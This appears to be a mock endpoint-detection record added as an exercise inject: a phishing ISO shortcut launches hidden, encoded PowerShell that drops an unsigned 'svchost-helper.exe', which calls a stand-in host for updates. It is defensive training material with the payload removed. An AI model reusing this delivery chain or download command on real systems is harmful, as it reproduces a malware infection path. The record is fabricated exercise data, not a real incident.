@@ -1,0 +1,26 @@
+# source: CrowdStrike Falcon (Detections)
+# how: opened the detection on WKS-CORP-14 from the console
+# finds: Mina (Corporate IT), board #1
+# when: T+0010; detection fired 2026-06-15 08:41 UTC
+
+Detection ID: ldt:1a2b3c:88241
+Severity: High (70)  Tactic: Execution  Technique: T1204.002 User Execution: Malicious File
+Host: WKS-CORP-14   (wks-corp-14.halcyon.test)   Sensor: 7.18
+User: HALCYON\j.harbor   (j.harbor@halcyon.test)
+Timestamp: 2026-06-15T08:41:19Z
+
+Process tree:
+  explorer.exe
+   └─ C:\Windows\System32\cmd.exe /c start D:\Manifest.lnk
+       └─ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -nop -w hidden -enc <base64 removed>
+           └─ C:\Users\j.harbor\AppData\Local\Temp\svchost-helper.exe
+
+File: D:\Manifest.lnk
+  SHA-256: a1ba4d54505ec9f663874895d7ead9e1f018e79def8737252b6fa1c86ddd8915
+Mounted image: Invoice_Q2_Manifest.iso
+  SHA256=e3c8a000672b4977de8af1988fd83cb2b78d41bf40231dad737e52b042b67745
+Payload: C:\Users\j.harbor\AppData\Local\Temp\svchost-helper.exe
+  SHA-256: a77ed3139149a9357b57fe20f9533789f82571d7b18eb87df52c231703025207
+  MD5: db0b32df282cc1b5c50032223c0dacae
+  Signer: (none - unsigned)
+  CommandLine: svchost-helper.exe /q https://cdn.vessel-tracking.example/update
